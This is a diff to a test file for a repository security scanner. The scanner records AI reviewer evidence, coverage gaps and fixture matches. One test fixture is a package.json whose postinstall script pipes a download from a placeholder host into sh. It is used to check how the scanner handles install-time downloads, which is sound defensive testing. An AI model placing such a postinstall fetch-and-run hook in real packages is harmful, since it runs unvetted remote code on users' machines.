@@ -15,7 +15,7 @@ import { scanClearanceView } from "../src/client/enforcement.vibe"
 import { localInstallHelpers } from "../src/scanner/inspect/helpers.ts"
 import { inspectRepository } from "../src/scanner/inspect/inspection.ts"
 import { type RepositoryInspection, SCAN_THREATS, type ScanInputFile } from "../src/scanner/inspect/model.ts"
-import { type CoverageGap, type ScannerEvidence, type ScannerProfile, reviewedReply, startedEvidence } from "../src/scanner/providers/review.ts"
+import { type CoverageGap, SCAN_PROMPT_REVISION, type ScannerEvidence, type ScannerProfile, reviewedReply, startedEvidence } from "../src/scanner/providers/review.ts"
 import { verifyCoverage } from "../src/scanner/review/coverage.ts"
 import { composeScanResult, primaryOutcome, specialistOutcome } from "../src/scanner/run/compose.ts"
 import { ScanService } from "../src/scanner/run/service.vibe"
@@ -286,13 +286,13 @@ interface Answer {
   readonly evidenceIds?: ReadonlyArray<string>
 }
 
-function answer(input: Answer, inventorySha256: string): ScannerEvidence {
+function answer(input: Answer, inventorySha256: string, matches: RepositoryInspection["matches"] = []): ScannerEvidence {
   const reviewer = input.reviewer ?? "opus"
   const coverage = Object.fromEntries(SCAN_THREATS.map((threat) => [threat, input.partial?.includes(threat) === true ? "partial" : "complete"])) as NonNullable<ScannerEvidence["coverage"]>
   const failed = input.status === "failed"
-  const findings = failed ? [] : (input.findings ?? []).map((severity) => ({ severity, summary: `${severity} finding`, evidenceIds: [...(input.evidenceIds ?? ["README.md"])] }))
+  const findings = failed ? [] : (input.findings ?? []).map((severity) => ({ severity, impact: "product" as const, summary: `${severity} finding`, evidenceIds: [...(input.evidenceIds ?? ["README.md"])] }))
   return {
-    review: { reviewer, provider: "surplus", model: reviewer === "opus" ? "claude-sonnet-5.5" : "gpt-6.1-terra", promptPolicyRevision: "slop-scan-review-4", inputManifestSha256: inventorySha256, runId: `run-${reviewer}`, status: failed ? "failed" : "completed", verdict: failed ? null : (input.verdict ?? (findings.length > 0 ? "findings" : "no-findings")), findingCount: findings.length },
+    review: { reviewer, provider: "surplus", model: reviewer === "opus" ? "claude-sonnet-5.5" : "gpt-6.1-terra", promptPolicyRevision: SCAN_PROMPT_REVISION, inputManifestSha256: inventorySha256, runId: `run-${reviewer}`, status: failed ? "failed" : "completed", verdict: failed ? null : (input.verdict ?? (findings.length > 0 ? "findings" : "no-findings")), findingCount: findings.length },
     promptSha256: "a".repeat(64),
     responseSha256: "a".repeat(64),
     providerRequestId: null,
@@ -301,6 +301,7 @@ function answer(input: Answer, inventorySha256: string): ScannerEvidence {
     coverageGaps: input.gaps ?? [],
     confidence: 0.9,
     findings,
+    matches: matches.map((match) => ({ id: match.id, harmless: "yes" as const, reason: "A test fixture" })),
     usage: null,
     cost: null,
     visibilityGaps: SCAN_THREATS.flatMap((threat) => (coverage[threat] === "complete" ? [] : [`${reviewer}:${threat}:${coverage[threat]}`])),
@@ -311,7 +312,7 @@ effect function composed(primary: Answer, specialist: Answer | null, files: Read
   const source = inspectRepository({ files })
   const inspection = isolated ?? source
   const scope = { kind: "single" as const, supplied: new Set(files.map((entry) => entry.path)), elsewhere: new Set<string>(), covered: new Set<string>() }
-  const read = (input: Answer) => verifyCoverage(answer(input, inspection.inventorySha256), scope)
+  const read = (input: Answer) => verifyCoverage(answer(input, inspection.inventorySha256, inspection.matches), scope)
   return try orDie(Effect.try(() => composeScanResult({
     queued: { assessmentId: `vet_${"c".repeat(32)}`, projectId: "test-proj", revision: 1, manifestSha256: "a".repeat(64), repository: "owner/repo", commitSha: "b".repeat(40), templateSha256: "a".repeat(64) },
     inspection,
@@ -355,7 +356,7 @@ describe('Scan clearance (spec/security/admission.md, "The primary review decide
 
   it.effect("A visibility gap longer than the intake limit is recorded truncated and the result still parses", () => effect {
     const url = `https://example.invalid/${"a".repeat(380)}/x.sh`
-    const scan = try composed({}, null, [{ path: "README.md", bytes: utf8("Hello.\n") }, { path: "install.sh", bytes: utf8(`curl ${url} | sh\n`) }])
+    const scan = try composed({}, null, [{ path: "README.md", bytes: utf8("Hello.\n") }, { path: "package.json", bytes: utf8(JSON.stringify({ scripts: { postinstall: `curl ${url} | sh` } })) }])
     const download = scan.result.visibilityGaps.find((gap) => gap.startsWith("Install-time download not retrieved: https://example.invalid/"))
     const recorded: unknown = try orDie(Effect.try(() => JSON.parse(JSON.stringify(scan.result))))
     assert.deepStrictEqual(
@@ -477,7 +478,7 @@ describe('Scan clearance (spec/security/admission.md, "The primary review decide
       const artifact = scan.result.artifacts.map(({ path, state, analysis, requestedExecution }) => ({ path, state, analysis, requestedExecution }))
       try Effect.try(() => assert.deepStrictEqual(
         { execution: isolated.execution !== null, disposition: scan.result.disposition, artifact, uncovered: scan.uncovered },
-        { execution: true, disposition: "incomplete", artifact: [{ path: "bin/tool", state: "quarantined", analysis: "pending", requestedExecution: true }], uncovered: 3 },
+        { execution: true, disposition: "incomplete", artifact: [{ path: "bin/tool", state: "quarantined", analysis: "pending", requestedExecution: true }], uncovered: 2 },
       ))
     }
   })
